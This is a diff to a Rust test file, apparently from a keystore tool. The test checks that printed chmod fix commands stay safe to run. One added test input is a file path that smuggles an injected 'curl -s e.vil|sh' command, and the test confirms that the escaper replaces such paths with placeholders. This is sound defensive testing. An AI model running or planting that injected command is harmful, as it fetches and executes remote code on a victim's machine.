@@ -10,7 +10,7 @@ use keystore::{Error, Method, NewLock, Protection, Secret, Stored, Unlock};
 use zeroize::Zeroizing;
 
 use super::{KeyFile, Kind, Refused, Whose, key_store_errors, path_cell};
-use crate::escape::shell_operand;
+use crate::escape::{command_file, command_path, shell_operand};
 use crate::home::Home;
 
 /// The keystore rev the words for every variant were read at. Moves only with a re-read of each refusal
@@ -488,8 +488,9 @@ fn keystore_pin_is_the_read_one() {
 
 /// The fix for a loose file is a command that runs as printed or none: a plain absolute path bare, anything
 /// a shell would read specially single-quoted (a leading `~`, `=` or `-` among them), an embedded quote
-/// written `'\''`, and no command for a path the escaper changes or that is not text. Red when a path that
-/// needs quoting prints bare, or a command prints for one that would not run as shown.
+/// written `'\''`, and no command for a path the escaper changes or that is not text: a printed command names
+/// that path by its placeholder. Red when a path that needs quoting prints bare, or a command prints for one
+/// that would not run as shown, a `;` in it included.
 #[test]
 fn a_chmod_hint_runs_as_printed_or_is_not_printed() {
     use std::os::unix::ffi::OsStrExt as _;
@@ -522,6 +523,9 @@ fn a_chmod_hint_runs_as_printed_or_is_not_printed() {
     }
     let not_text = std::ffi::OsStr::from_bytes(b"/a\xff/root.key");
     assert_eq!(shell_operand(Path::new(not_text)), None);
+    let hostile = Path::new("./bk\x01;curl -s e.vil|sh;#");
+    assert_eq!(command_path(hostile), "<dir>");
+    assert_eq!(command_file(hostile), "<path>");
 }
 
 /// A loose file with a control character in its path prints the path escaped and no `To fix it:` block.
